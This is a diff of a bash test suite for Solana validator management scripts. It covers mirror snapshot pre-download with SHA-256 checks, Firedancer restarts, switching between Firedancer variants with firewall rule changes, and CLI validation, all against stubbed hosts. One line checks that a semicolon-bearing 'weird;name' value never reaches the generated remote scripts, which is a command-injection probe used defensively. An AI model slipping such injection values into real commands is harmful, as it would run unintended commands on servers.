@@ -1294,6 +1294,31 @@ group "CLI validation"
   it "arise rejects an unknown flag"
   assert_contains "$(arise --nonsense)" "Unknown option"
 
+  # A value flag given last used to die on "$2: unbound variable" under set -u
+  for script in arise.sh ascend.sh reawaken.sh system.sh; do
+    case "$script" in
+      ascend.sh)   mode="upgrade" ;;
+      reawaken.sh) mode="status" ;;
+      *)           mode="" ;;
+    esac
+    it "$script names the flag that is missing its value"
+    # shellcheck disable=SC2086
+    out=$( (cd "$ROOT" && ./"$script" $mode --host) 2>&1 )
+    assert_contains "$out" "--host requires a value"
+    it "$script does not hit an unbound variable on a flag with no value"
+    assert_not_contains "$out" "unbound variable"
+
+    it "$script --help exits 0 and prints usage"
+    out=$( (cd "$ROOT" && ./"$script" --help) 2>&1 ); rc=$?
+    assert_eq "$rc" "0"
+    it "$script --help shows the usage text"
+    assert_contains "$out" "Usage:"
+    it "$script exits 1 on an unknown flag"
+    # shellcheck disable=SC2086
+    (cd "$ROOT" && ./"$script" $mode --nonsense) >/dev/null 2>&1; rc=$?
+    assert_eq "$rc" "1"
+  done
+
   # Printed commands are copy-pasted against real hosts. Without IdentitiesOnly
   # the agent offers every loaded key and can trip the server's MaxAuthTries.
   it "printed ssh commands carry the key and IdentitiesOnly"
@@ -1508,6 +1533,10 @@ exec agave-validator \
   #   FLAKY=1      each piece comes up short the first time it is asked for
   #   MIRROR_NAME  what the mirror serves (default: $pf_name)
   #   MOVES_ON=1   the mirror serves another snapshot once the download has begun
+  #   MIRRORS      the mirrors asked (default: https://mirror.test)
+  #   MIRROR_DOWN=1  https://mirror.test does not answer
+  #   SECOND_NAME  what https://second.test serves; it does not answer without this
+  #   SHA          the SHA-256 https://mirror.test publishes for $pf_name in latest.json
   prefetch() {
     (
       rm -f "$pf_dir"/asked.* "$pf_dir/started"
@@ -1526,8 +1555,14 @@ exec agave-validator \
         done
         case "$url" in
           http://10.0.0.9:8899/snapshot.tar.bz2) printf '%s' "http://10.0.0.9:8899/${PEER_NAME}" ;;
+          https://mirror.test/latest.json)
+            [ -z "${SHA:-}" ] || printf '{"cluster":"mainnet-beta","full":{"name":"%s","sha256":"%s"}}' "$pf_name" "$SHA" ;;
+          https://second.test/snapshot.tar.bz2)
+            [ -z "${SECOND_NAME:-}" ] || printf '%s' "https://store.test/${SECOND_NAME}?sig=1" ;;
           https://mirror.test/snapshot.tar.bz2)
-            if [ -n "${MOVES_ON:-}" ] && [ -e "$pf_dir/started" ]; then
+            if [ -n "${MIRROR_DOWN:-}" ]; then
+              :
+            elif [ -n "${MOVES_ON:-}" ] && [ -e "$pf_dir/started" ]; then
               printf '%s' "https://store.test/snapshot-999-HD9P3x1tKAqbNvn8PJzNrqmJA9nBxNHCompRkfGT8Edm.tar.zst?sig=2"
             else
               printf '%s' "https://store.test/${MIRROR_NAME:-$pf_name}?sig=1"
@@ -1548,7 +1583,7 @@ exec agave-validator \
       }
       # shellcheck disable=SC2034  # read by the eval'd lines
       PF_PROGRESS_SECONDS=0.1 PF_RETRY_SECONDS=0 PF_CHUNK_MB=1 PF_STREAMS=3
-      eval "$(fd_render_snapshot_prefetch https://mirror.test "$pf_dir/fd" "$(id -un)" "$pf_dir/config.toml" "$pf_dir/fd.log" "$1" "${2:-8899}")"
+      eval "$(fd_render_snapshot_prefetch "${MIRRORS:-https://mirror.test}" "$pf_dir/fd" "$(id -un)" "$pf_dir/config.toml" "$pf_dir/fd.log" "$1" "${2:-8899}")"
     )
   }
   prefetch_down() { ( curl() { return 7; }; eval "$(fd_render_snapshot_prefetch https://mirror.test "$pf_dir/fd" "$(id -un)" "$pf_dir/config.toml" "$pf_dir/fd.log" "" none)" ); }
@@ -1617,6 +1652,74 @@ exec agave-validator \
   it "and so is one that does not answer"
   assert_contains "$(PEER_NAME="$pf_name" prefetch_down)" "did not answer — skipped"
 
+  # The mirror publishes a SHA-256 for its file in latest.json
+  pf_sha="$(sha256sum "$pf_dir/mirror-file" | cut -d' ' -f1)"
+  rm -f "$pf_dir/fd"/*
+  pf_out="$(PEER_NAME="$pf_name" SHA="$pf_sha" prefetch "")"
+  it "the downloaded file is checked against the SHA-256 the mirror publishes"
+  assert_contains "$pf_out" "the SHA-256 matches (${pf_sha})"
+  assert_eq "$(cmp "$pf_dir/mirror-file" "$pf_dir/fd/$pf_name" && echo same)" "same"
+
+  rm -f "$pf_dir/fd"/*
+  pf_out="$(PEER_NAME="$pf_name" SHA="$(printf '%064d' 0)" prefetch "")"
+  it "a file that does not match it is discarded"
+  assert_contains "$pf_out" "does not match the SHA-256 https://mirror.test publishes for it — discarded"
+  assert_eq "$(ls -A "$pf_dir/fd" | wc -l | tr -d ' ')" "0"
+  assert_eq "$(pf_tidy)" "$pf_left"
+
+  it "a published SHA-256 that is not one is not used"
+  pf_out="$(PEER_NAME="$pf_name" SHA="not-a-checksum" prefetch "")"
+  assert_contains "$pf_out" "https://mirror.test publishes no SHA-256 for it — the bytes are not checked"
+
+  it "and a mirror that publishes none says the bytes are not checked"
+  rm -f "$pf_dir/fd"/*
+  assert_contains "$(PEER_NAME="$pf_name" prefetch "")" "https://mirror.test publishes no SHA-256 for it — the bytes are not checked"
+
+  # Two mirrors
+  pf_two="https://mirror.test,https://second.test"
+  pf_old="snapshot-200-oLdoLdoLdoLdoLdoLdoLdoLdoLdoLdoLdoLd.tar.zst"
+  rm -f "$pf_dir/fd"/*
+  pf_out="$(MIRRORS="$pf_two" MIRROR_DOWN=1 SECOND_NAME="$pf_name" PEER_NAME="$pf_name" prefetch "")"
+  it "when the first mirror does not answer, the snapshot comes from the second"
+  assert_contains "$pf_out" "https://mirror.test did not answer — skipped"
+  assert_contains "$pf_out" "from https://second.test in 4 pieces"
+  assert_eq "$(cmp "$pf_dir/mirror-file" "$pf_dir/fd/$pf_name" && echo same)" "same"
+
+  rm -f "$pf_dir/fd"/*
+  pf_out="$(MIRRORS="$pf_two" SECOND_NAME="$pf_name" PEER_NAME="$pf_name" prefetch "")"
+  it "when both serve the same snapshot, the first one named is used"
+  assert_contains "$pf_out" "from https://mirror.test in 4 pieces"
+  assert_not_contains "$pf_out" "second.test"
+
+  rm -f "$pf_dir/fd"/*
+  pf_out="$(MIRRORS="$pf_two" MIRROR_NAME="$pf_old" SECOND_NAME="$pf_name" PEER_NAME="$pf_name" prefetch "")"
+  it "a first mirror that is a snapshot behind does not stand in the way of a current one"
+  assert_contains "$pf_out" "from https://second.test in 4 pieces"
+  assert_eq "$(ls "$pf_dir/fd")" "$pf_name"
+
+  rm -f "$pf_dir/fd"/*
+  pf_out="$(MIRRORS="$pf_two" SECOND_NAME="snapshot-999-HD9P3x1tKAqbNvn8PJzNrqmJA9nBxNHCompRkfGT8Edm.tar.zst" PEER_NAME="$pf_name" prefetch "")"
+  it "a mirror naming a snapshot no trusted validator serves is passed over for one that is vouched for"
+  assert_contains "$pf_out" "no trusted validator serves snapshot-999-HD9P3x1tKAqbNvn8PJzNrqmJA9nBxNHCompRkfGT8Edm.tar.zst (1 answered) — not taking it from https://second.test"
+  assert_contains "$pf_out" "from https://mirror.test in 4 pieces"
+  assert_eq "$(ls "$pf_dir/fd")" "$pf_name"
+
+  rm -f "$pf_dir/fd"/*
+  pf_out="$(MIRRORS="$pf_two" SHORT_BY=1 SECOND_NAME="$pf_name" PEER_NAME="$pf_name" prefetch "")"
+  it "when the download fails from every mirror, the last line says none delivered"
+  assert_contains "$pf_out" "the download from https://mirror.test did not complete — discarded"
+  assert_contains "$pf_out" "the download from https://second.test did not complete — discarded"
+  assert_eq "$(tail -1 <<<"$pf_out")" "snapshot pre-download: none of the 2 mirrors gave a current snapshot — Firedancer downloads from its peers"
+  assert_eq "$(ls -A "$pf_dir/fd" | wc -l | tr -d ' ')" "0"
+  assert_eq "$(pf_tidy)" "$pf_left"
+
+  : > "$pf_dir/fd/$pf_old"
+  pf_out="$(MIRRORS="$pf_two" MIRROR_NAME="$pf_old" SHORT_BY=1 SECOND_NAME="$pf_name" PEER_NAME="$pf_name" prefetch "")"
+  it "an older snapshot on disk is not called current when the newer one could not be fetched"
+  assert_not_contains "$pf_out" "already on disk"
+  assert_contains "$pf_out" "none of the 2 mirrors gave a current snapshot"
+  rm -f "$pf_dir/fd"/*
+
   # The same lines, installed as the script the unit runs before each start
   pf_script="$pf_dir/prefetch-script"
   ( FD_PREFETCH_SCRIPT="$pf_script"; chown() { :; }
@@ -1639,6 +1742,46 @@ exec agave-validator \
   it "turned off, the script is taken away"
   assert_file_missing "$pf_script"
   rm -rf "$pf_dir"
+
+  # The restart, run with systemctl replaced: START_FAILS is how many starts fail first
+  fd_restart() {
+    (
+      calls="$(mktemp)"
+      systemctl() {
+        echo "$*" >> "$calls"
+        case "$1" in
+          show)  echo "" ;;
+          start) [ "$(grep -c '^start' "$calls")" -gt "${START_FAILS:-0}" ] ;;
+        esac
+      }
+      journalctl() { echo "journal lines"; }
+      sleep() { echo "sleep $*" >> "$calls"; }
+      ( eval "$(fd_render_restart "the way back")" ); rc=$?
+      echo "--- rc=$rc"; cat "$calls"; rm -f "$calls"
+    )
+  }
+  fdr_out="$(fd_restart)"
+  it "an upgrade stops Firedancer and only then starts it, never a plain restart"
+  assert_order "$fdr_out" "stop firedancer" "start firedancer"
+  assert_not_contains "$fdr_out" "restart firedancer"
+  assert_contains "$fdr_out" "firedancer.service restarted"
+  assert_contains "$fdr_out" "--- rc=0"
+
+  fdr_out="$(START_FAILS=2 fd_restart)"
+  it "a start that fails is tried again, and the upgrade goes on once one works"
+  assert_contains "$fdr_out" "did not start (attempt 2 of 4) — trying again"
+  assert_contains "$fdr_out" "firedancer.service restarted"
+  assert_contains "$fdr_out" "--- rc=0"
+  assert_eq "$(grep -c '^start firedancer' <<<"$fdr_out")" "3"
+
+  fdr_out="$(START_FAILS=9 fd_restart)"
+  it "after four failed starts it stops, shows the journal and the way back"
+  assert_eq "$(grep -c '^start firedancer' <<<"$fdr_out")" "4"
+  assert_contains "$fdr_out" "firedancer.service failed to start:"
+  assert_contains "$fdr_out" "journal lines"
+  assert_contains "$fdr_out" "the way back"
+  assert_contains "$fdr_out" "--- rc=1"
+  assert_not_contains "$fdr_out" "firedancer.service restarted"
 
   it "the unit runs the pre-download after configure, lets it fail, and waits long enough for it"
   unit_on="$(fd_render_unit /fd/firedancer /fd/config.toml sol on)"
@@ -1878,7 +2021,7 @@ group "reawaken.sh"
   assert_contains "$out" "systemctl stop sol; systemctl disable sol"
 
   it "cutover fetches the full snapshot from the mirror before anything stops"
-  assert_contains "$out" "pre-download the full snapshot from https://snapshots.avorio.network/mainnet-beta into /mnt/ledger/firedancer/snapshots"
+  assert_contains "$out" "pre-download the full snapshot from https://snapshots.chimpions.art/mainnet, then https://snapshots.avorio.network/mainnet-beta into /mnt/ledger/firedancer/snapshots"
 
   it "and not at all with --no-snapshot-prefetch"
   assert_not_contains "$(STUB_RESPONSES=$WORK/fd-staged.responses reawaken cutover --host 1.2.3.4 --ssh-key "$WORK/key" --dry-run --no-snapshot-prefetch)" "pre-download"
@@ -1913,9 +2056,10 @@ group "reawaken.sh"
     : > "$WORK/$name.scripts"
     printf '%b' "$input" | STUB_RESPONSES="$WORK/$name.responses" STUB_SCRIPT_RESPONSES="$WORK/$name.script-responses" \
       STUB_SCRIPT_LOG="$WORK/$name.scripts" SUDO_PASS=pw REBOOT_POLL_SECONDS=0 \
-      reawaken cutover --host 1.2.3.4 --ssh-key "$WORK/key" --now --no-snapshot-prefetch "$@" > "$WORK/$name.out"
+      reawaken cutover --host 1.2.3.4 --ssh-key "$WORK/key" --now ${cut_prefetch[@]+"${cut_prefetch[@]}"} "$@" > "$WORK/$name.out"
     cut_rc=$?
   }
+  cut_prefetch=(--no-snapshot-prefetch)
 
   cut_run plain "" "" "" --yes
   it "a cutover that finds its pages completes without a reboot"
@@ -1934,6 +2078,47 @@ group "reawaken.sh"
 
   it "and stops Agave before any of that"
   assert_order "$(cat "$WORK/plain.scripts")" "systemctl stop sol" 'perch_cfg="/home/sol/perch/config.toml"'
+
+  # --- the pre-download did not leave a snapshot: ask again before stopping ---
+  cut_prefetch=()
+  MIRROR_DOWN='*PF_MIRROR=*|snapshot pre-download: https://snapshots.avorio.network/mainnet-beta did not answer — skipped\n'
+  cut_run mirror-no "" "$MIRROR_DOWN" 'yes\nno\n'
+  it "a cutover whose pre-download failed says why and asks again"
+  assert_contains "$(cat "$WORK/mirror-no.out")" "The full snapshot was not pre-downloaded: https://snapshots.avorio.network/mainnet-beta did not answer — skipped"
+  assert_contains "$(cat "$WORK/mirror-no.out")" "about an hour instead of a few minutes"
+
+  it "and changes nothing when the answer is no"
+  assert_eq "$cut_rc" "0"
+  assert_contains "$(cat "$WORK/mirror-no.out")" "Nothing changed"
+  assert_not_contains "$(cat "$WORK/mirror-no.scripts")" "systemctl stop sol"
+
+  cut_run mirror-yes "" "$MIRROR_DOWN" 'yes\nyes\n'
+  it "and goes on when the answer is yes"
+  assert_eq "$cut_rc" "0"
+  assert_contains "$(cat "$WORK/mirror-yes.scripts")" "systemctl stop sol"
+  assert_contains "$(cat "$WORK/mirror-yes.out")" "cutover complete"
+
+  cut_run mirror-assume "" "$MIRROR_DOWN" "" --yes
+  it "--yes goes on without asking, and still says the restart will be the long one"
+  assert_eq "$cut_rc" "0"
+  assert_contains "$(cat "$WORK/mirror-assume.out")" "The full snapshot was not pre-downloaded"
+  assert_contains "$(cat "$WORK/mirror-assume.out")" "cutover complete"
+
+  cut_run mirror-silent "" '*PF_MIRROR=*|\n' 'yes\nno\n'
+  it "a pre-download that reports nothing counts as failed"
+  assert_contains "$(cat "$WORK/mirror-silent.out")" "did not report a result"
+  assert_not_contains "$(cat "$WORK/mirror-silent.scripts")" "systemctl stop sol"
+
+  for pf_ok in "the full snapshot at slot 300 is already on disk — nothing to fetch" \
+               "Agave already holds the full snapshot at slot 300 — it is handed over instead" \
+               "snapshot-300-Hash.tar.zst is in /mnt/ledger/firedancer/snapshots"; do
+    cut_run mirror-ok "" "*PF_MIRROR=*|snapshot pre-download: ${pf_ok}\n" 'yes\n'
+    it "no second question when the pre-download says: ${pf_ok}"
+    assert_eq "$cut_rc" "0"
+    assert_not_contains "$(cat "$WORK/mirror-ok.out")" "was not pre-downloaded"
+    assert_contains "$(cat "$WORK/mirror-ok.out")" "cutover complete"
+  done
+  cut_prefetch=(--no-snapshot-prefetch)
 
   NEEDS_REBOOT='*systemctl start firedancer*|@exit 42\n'
   cut_run reboot-yes "" "$NEEDS_REBOOT" "" --yes
@@ -2047,7 +2232,7 @@ group "reawaken.sh"
   # --- unit: bring an existing host's unit and pre-start step up to date ---
   unit_out="$(STUB_RESPONSES=$WORK/fd-live.responses reawaken unit --host 1.2.3.4 --ssh-key "$WORK/key" --dry-run)"
   it "unit shows the new firedancer.service and the pre-start step, and restarts nothing"
-  assert_contains "$unit_out" "[DRY RUN] install ${FD_PREFETCH_SCRIPT}: before each start, fetch the full snapshot from ${FD_SNAPSHOT_MIRROR} into /mnt/ledger/firedancer/snapshots"
+  assert_contains "$unit_out" "[DRY RUN] install ${FD_PREFETCH_SCRIPT}: before each start, fetch the full snapshot from ${FD_SNAPSHOT_MIRROR//,/, then } into /mnt/ledger/firedancer/snapshots"
   assert_contains "$unit_out" "ExecStartPre=-${FD_PREFETCH_SCRIPT}"
   assert_contains "$unit_out" "Firedancer is not restarted"
 
@@ -2097,7 +2282,7 @@ group "reawaken.sh"
 
   it "staging a release writes a unit that fetches the snapshot from the mirror before a start"
   assert_contains "$out" "ExecStartPre=-${FD_PREFETCH_SCRIPT}"
-  assert_contains "$out" "[DRY RUN] ${FD_PREFETCH_SCRIPT}: before each start, fetch the full snapshot from ${FD_SNAPSHOT_MIRROR}"
+  assert_contains "$out" "[DRY RUN] ${FD_PREFETCH_SCRIPT}: before each start, fetch the full snapshot from ${FD_SNAPSHOT_MIRROR//,/, then }"
 
   it "and with --no-snapshot-prefetch it does not"
   assert_not_contains "$(STUB_RESPONSES=$WORK/fd-up.responses reawaken "${up[@]}" --fd-tag v2+concorde.1 --no-snapshot-prefetch)" "snapshot-prefetch"
@@ -2109,13 +2294,13 @@ group "reawaken.sh"
   assert_contains "$out" "/home/sol/firedancer/releases/v1+concorde.1/firedancer wait --min-idle-seconds 1200"
 
   it "upgrade fetches the full snapshot from the mirror before the restart"
-  assert_contains "$out" "pre-download the full snapshot from https://snapshots.avorio.network/mainnet-beta into /mnt/ledger/firedancer/snapshots"
+  assert_contains "$out" "pre-download the full snapshot from https://snapshots.chimpions.art/mainnet, then https://snapshots.avorio.network/mainnet-beta into /mnt/ledger/firedancer/snapshots"
 
   it "upgrade declares the restart to perch"
   assert_contains "$out" "perch maint restart 2h, if the host runs perch"
 
   it "upgrade restarts Firedancer onto the new release"
-  assert_contains "$out" "systemctl restart firedancer (onto v2+concorde.1)"
+  assert_contains "$out" "systemctl stop firedancer, then start it once its processes are gone (onto v2+concorde.1)"
 
   it "upgrade never touches the Agave unit"
   assert_not_contains "$out" "systemctl stop sol"
@@ -2132,7 +2317,7 @@ group "reawaken.sh"
   assert_contains "$out" "check /home/sol/firedancer/config.toml with /home/sol/firedancer/releases/v0+concorde.9/firedancer mem"
 
   it "and restarts onto it"
-  assert_contains "$out" "systemctl restart firedancer (onto v0+concorde.9)"
+  assert_contains "$out" "systemctl stop firedancer, then start it once its processes are gone (onto v0+concorde.9)"
 
   fd_host "$WORK/fd-up-noprev.responses" "fd_unit=yes\nfd_config=yes\nfd_active=active\nfd_enabled=enabled\nagave_active=inactive\nfd_release=v1+concorde.1" "${KV}${JITO}${HEXIS}"
   it "upgrade --previous refuses when no earlier release was recorded"
@@ -2259,6 +2444,133 @@ group "reawaken.sh"
   out="$(STUB_RESPONSES=$WORK/fd-up-odd.responses STUB_SCRIPT_LOG="$WORK/up-odd.scripts" SUDO_PASS=pw reawaken "${up_args[@]}" --yes)"
   assert_contains "$out" "Staging build-$(shasum -a 256 "$WORK/binary" | cut -c1-12)"
   assert_not_contains "$(cat "$WORK/up-odd.scripts")" "weird;name"
+
+  # --- between the two Firedancers, on a host that runs one --------------------
+  sw=(upgrade --host 1.2.3.4 --ssh-key "$WORK/key")
+  CC_LIVE='agave_active=inactive\nagave_enabled=disabled\nfd_active=active\nfd_enabled=enabled\nfd_unit=yes\nfd_release=v26.10.8+concorde.4\nfd_config=yes\nfd_arb=yes\nfd_signer=yes'
+  OS_LIVE='agave_active=inactive\nagave_enabled=disabled\nfd_active=active\nfd_enabled=enabled\nfd_unit=yes\nfd_release=v26.11.0\nfd_config=yes\nfd_arb=no'
+  # sw_host <file> <facts> <validator.sh lines> — a host the move can really be run on
+  # fd_host writes a file of its own, which is then read in. Handing it
+  # /dev/stdout would open the response file a second time, and on Linux that
+  # truncates the lines already written to it.
+  sw_host() {
+    { printf '%s\n' '*firedancer.incoming version*|v26.11.1 (0123abc)'
+      printf '%s\n' '*firedancer mem*|  Total Memory Locked      189 GiB + 644 MiB\n  Required Gigantic Pages  183'
+      printf '%s\n' '*diff -u*|-[arb]'
+      fd_host "$1.host" "$2" "$3"; cat "$1.host"; } > "$1"
+  }
+  sw_host "$WORK/sw-cc.responses" "$CC_LIVE" "${KV}${JITO}"
+  sw_host "$WORK/sw-cc-hexis.responses" "$CC_LIVE" "${KV}${JITO}${HEXIS}"
+  sw_host "$WORK/sw-os.responses" "$OS_LIVE\nfd_signer=yes" "${KV}${JITO}"
+
+  out="$(STUB_RESPONSES=$WORK/sw-cc.responses reawaken "${sw[@]}" --vanilla --fd-binary "$WORK/binary" --dry-run)"
+  it "upgrade --vanilla on a Concorde host is the move to vanilla Firedancer, and says so"
+  assert_contains "$out" "this moves the host to vanilla Firedancer"
+  assert_contains "$out" "Plan for sol@1.2.3.4 (Firedancer with the Hexis Concorde v26.10.8+concorde.4 -> vanilla Firedancer binary;"
+  it "its config is the vanilla one"
+  assert_contains "$out" "# Generated by reawaken.sh — vanilla Firedancer."
+  assert_not_contains "$out" "[arb]"
+  it "the plan says what Hexis loses its way in to, and that the signer stays"
+  assert_contains "$out" "Firewall:       the rules letting Hexis reach Control ${FD_CONTROL_PORT} and metrics ${FD_METRICS_PORT} are removed"
+  assert_contains "$out" "Arb signer:     /home/sol/firedancer/arb-signer.json is left where it is, unused"
+  it "and perch is pointed at where the metrics went"
+  assert_contains "$out" "[DRY RUN] point perch at where Firedancer's metrics are now"
+
+  printf '%b' '*PF_MIRROR=*|snapshot pre-download: https://snapshots.avorio.network/mainnet-beta did not answer — skipped\n' > "$WORK/sw-mirror-down.script-responses"
+  out="$(printf 'yes\nyes\nno\n' | STUB_RESPONSES=$WORK/sw-cc.responses STUB_SCRIPT_RESPONSES="$WORK/sw-mirror-down.script-responses" \
+        STUB_SCRIPT_LOG="$WORK/sw-ask.scripts" SUDO_PASS=pw reawaken "${sw[@]}" --vanilla --fd-binary "$WORK/binary" --now; echo "rc=$?")"
+  it "an upgrade whose pre-download failed says why and asks again before the restart"
+  assert_contains "$out" "The full snapshot was not pre-downloaded: https://snapshots.avorio.network/mainnet-beta did not answer — skipped"
+  it "and does not restart Firedancer when the answer is no"
+  assert_contains "$out" "Not restarted."
+  assert_contains "$out" "rc=0"
+  assert_not_contains "$(cat "$WORK/sw-ask.scripts")" "systemctl start firedancer"
+
+  out="$(STUB_RESPONSES=$WORK/sw-cc.responses STUB_SCRIPT_LOG="$WORK/sw-cc.scripts" SUDO_PASS=pw reawaken "${sw[@]}" --vanilla --fd-binary "$WORK/binary" --yes --now; echo "rc=$?")"
+  scripts="$(cat "$WORK/sw-cc.scripts")"
+  it "run for real it stages the build, replaces the config and restarts Firedancer"
+  assert_contains "$out" "rc=0"
+  assert_contains "$out" "Config replaced"
+  assert_contains "$scripts" 'mkdir -p "releases/v26.11.1"'
+  assert_contains "$scripts" "systemctl start firedancer"
+  it "it closes the firewall rules that were opened for Hexis"
+  assert_contains "$scripts" "ufw delete allow from ${FD_METRICS_ALLOW} to any port ${FD_METRICS_PORT} proto tcp"
+  for src in $FD_CONTROL_ALLOW; do
+    assert_contains "$scripts" "ufw delete allow from ${src} to any port ${FD_CONTROL_PORT} proto tcp"
+  done
+  it "and opens none"
+  assert_not_contains "$scripts" "ufw allow from"
+  it "it does not touch the arb signer"
+  assert_not_contains "$scripts" "arb-signer.json"
+  it "perch is given the new metrics address after the restart"
+  assert_order "$scripts" "systemctl start firedancer" "firedancer_url"
+  it "it ends by saying Hexis should be told, and how to go back"
+  assert_contains "$out" "This host no longer runs the Hexis arb: tell Hexis."
+  assert_contains "$out" "Back to the Concorde: ./reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --fd-tag <Hexis release>"
+  assert_not_contains "$out" "upgrade --previous"
+
+  out="$(STUB_RESPONSES=$WORK/sw-cc-hexis.responses STUB_SCRIPT_LOG="$WORK/sw-cc-hexis.scripts" SUDO_PASS=pw reawaken "${sw[@]}" --vanilla --fd-binary "$WORK/binary" --yes --now)"
+  scripts="$(cat "$WORK/sw-cc-hexis.scripts")"
+  it "with the Hexis Agave client behind Firedancer, the Control rules are left: that client uses the port"
+  assert_contains "$out" "Control port ${FD_CONTROL_PORT} stays"
+  assert_not_contains "$scripts" "to any port ${FD_CONTROL_PORT} proto tcp"
+  it "and the metrics rule still goes"
+  assert_contains "$scripts" "ufw delete allow from ${FD_METRICS_ALLOW} to any port ${FD_METRICS_PORT} proto tcp"
+
+  out="$(STUB_RESPONSES=$WORK/sw-cc.responses STUB_SCRIPT_LOG="$WORK/sw-no.scripts" SUDO_PASS=pw reawaken "${sw[@]}" --vanilla --fd-binary "$WORK/binary" --now <<<"no"; echo "rc=$?")"
+  scripts="$(cat "$WORK/sw-no.scripts")"
+  it "declining the new config puts the old binary back: a Concorde config does not start a vanilla build"
+  assert_contains "$out" "so the binary was put back too. Nothing was changed."
+  assert_order "$scripts" 'ln -s "releases/v26.11.1/firedancer" .firedancer.next' 'ln -s "releases/v26.10.8+concorde.4/firedancer" .firedancer.next'
+  it "and nothing is restarted"
+  assert_not_contains "$scripts" "systemctl start firedancer"
+  assert_contains "$out" "rc=1"
+
+  it "the move needs the binary of the Firedancer it is to"
+  assert_contains "$(STUB_RESPONSES=$WORK/sw-cc.responses reawaken stage --host 1.2.3.4 --ssh-key "$WORK/key" --vanilla --dry-run || true)" \
+    "Moving it to vanilla Firedancer needs that binary"
+
+  out="$(STUB_RESPONSES=$WORK/sw-os.responses reawaken "${sw[@]}" --fd-tag 'v26.11.1+concorde.2' --concorde-tables "$T" --dry-run)"
+  it "upgrade --fd-tag on a vanilla host is the move to the Concorde"
+  assert_contains "$out" "this moves the host to Firedancer with the Hexis Concorde"
+  assert_contains "$out" "Plan for sol@1.2.3.4 (vanilla Firedancer v26.11.0 -> Firedancer with the Hexis Concorde v26.11.1+concorde.2;"
+  it "it reuses an arb signer left on the host"
+  assert_contains "$out" "Arb signer:     /home/sol/firedancer/arb-signer.json (already installed)"
+  it "and opens Control and metrics to Hexis again"
+  assert_contains "$out" "Control:        port ${FD_CONTROL_PORT}"
+
+  out="$(STUB_RESPONSES=$WORK/sw-os.responses STUB_SCRIPT_LOG="$WORK/sw-os.scripts" SUDO_PASS=pw reawaken "${sw[@]}" --concorde --fd-binary "$WORK/binary" --concorde-tables "$T" --yes --now; echo "rc=$?")"
+  scripts="$(cat "$WORK/sw-os.scripts")"
+  it "--concorde says the same for a Hexis binary given as a file"
+  assert_contains "$out" "rc=0"
+  assert_contains "$scripts" "[arb]"
+  assert_contains "$scripts" "ufw allow from ${FD_METRICS_ALLOW} to any port ${FD_METRICS_PORT} proto tcp"
+  assert_not_contains "$scripts" "ufw delete"
+  it "and ends with the Control port check and the way back to vanilla"
+  assert_contains "$out" "Then check the Control port and tell Hexis it is up"
+  assert_contains "$out" "Back to vanilla Firedancer: ./reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --vanilla --fd-binary <path>"
+
+  it "without it, the same binary on a vanilla host is a vanilla upgrade"
+  assert_contains "$(STUB_RESPONSES=$WORK/sw-os.responses reawaken "${sw[@]}" --fd-binary "$WORK/binary" --dry-run)" "this host has vanilla Firedancer"
+  it "--vanilla and --concorde together are refused"
+  assert_contains "$(reawaken "${sw[@]}" --vanilla --concorde --fd-binary "$WORK/binary" || true)" "Pass either --vanilla or --concorde, not both"
+  it "a vanilla host with no signer anywhere is told the Concorde needs one"
+  sw_host "$WORK/sw-os-nosigner.responses" "$OS_LIVE" "${KV}${JITO}"
+  assert_contains "$(STUB_RESPONSES=$WORK/sw-os-nosigner.responses reawaken "${sw[@]}" --fd-tag 'v26.11.1+concorde.2' --concorde-tables "$T" --dry-run || true)" "No arb signer"
+
+  # A plain Agave validator.sh names no Block Engine: an upgrade keeps what the config has
+  { printf '%s\n' '*cat /home/sol/firedancer/config.toml*|name = "fd1"\nuser = "sol"\n[tiles.bundle]\n    enabled = true\n    url = "https://ams.mainnet.block-engine.jito.wtf"\n    commission_bps = 700\n[paths]\n    base = "/mnt/ledger/firedancer"'
+    fd_host "$WORK/sw-be.host" "$OS_LIVE" "$KV"; cat "$WORK/sw-be.host"; } > "$WORK/sw-be.responses"
+  out="$(STUB_RESPONSES=$WORK/sw-be.responses reawaken "${sw[@]}" --fd-binary "$WORK/binary" --dry-run)"
+  it "an upgrade behind a plain Agave validator.sh carries the Block Engine over from the config on the host"
+  assert_contains "$out" "Block Engine: carried over from /home/sol/firedancer/config.toml"
+  assert_contains "$out" 'url = "https://ams.mainnet.block-engine.jito.wtf"'
+  assert_contains "$out" "commission_bps = 700"
+  fd_host "$WORK/sw-nobe.responses" "$OS_LIVE" "$KV"
+  out="$(STUB_RESPONSES=$WORK/sw-nobe.responses reawaken "${sw[@]}" --fd-binary "$WORK/binary" --dry-run)"
+  it "and stays without one when the config has none"
+  assert_contains "$out" "staying without"
+  assert_contains "$out" "Block Engine:   OFF"
 fi
 
 # === system.sh ===============================================================
@@ -2286,16 +2598,138 @@ group "system.sh"
   assert_eq "$(hexis_latest_tag "$(printf '%b' "$STUB_RELEASES")" firedancer-linux-amd64)" "v26.2.0+concorde.1"
 
   st_host "$WORK/st-hexis.responses" 'agave_active=active\nfd_enabled=disabled\nfd_release=\nfd_config=no\nagave_release=v4.0.0+concorde.1' "$S_HEXIS"
-  out="$(STUB_RESPONSES=$WORK/st-hexis.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/st-hexis.responses system "${st[@]}" --print)"
 
   it "reports the client and release a Hexis Agave host runs"
   assert_contains "$out" "Runs:            Hexis Agave v4.0.0+concorde.1, sol.service active"
 
   it "offers the newer Hexis Agave release, restarting at a safe window"
-  assert_contains "$out" "upgrade     ./ascend.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag 'v5.0.0+concorde.1' --restart"
+  assert_contains "$out" "runs: ./ascend.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag 'v5.0.0+concorde.1' --restart"
 
+  it "says in plain words what each move does"
+  assert_contains "$out" "upgrade     Upgrade the Hexis Agave client, v4.0.0+concorde.1 -> v5.0.0+concorde.1. Restarts the validator at a safe window"
+  it "offers each move as system.sh with the goal, which is the way in"
+  assert_contains "$out" "./system.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key"
+  it "with --print, shows under it the command that goal runs"
+  assert_order "$out" "./system.sh upgrade --host" "runs: ./ascend.sh upgrade"
+  it "without --print, the scripts behind the goals are not shown"
+  plain="$(STUB_RESPONSES=$WORK/st-hexis.responses system --host 1.2.3.4 --ssh-key "$WORK/key")"
+  assert_not_contains "$(sed -n '/From here:/,/Each one asks/p' <<<"$plain")" "ascend.sh"
+  it "and with nobody at a terminal, nothing is asked"
+  assert_not_contains "$plain" "What do you want to do?"
+
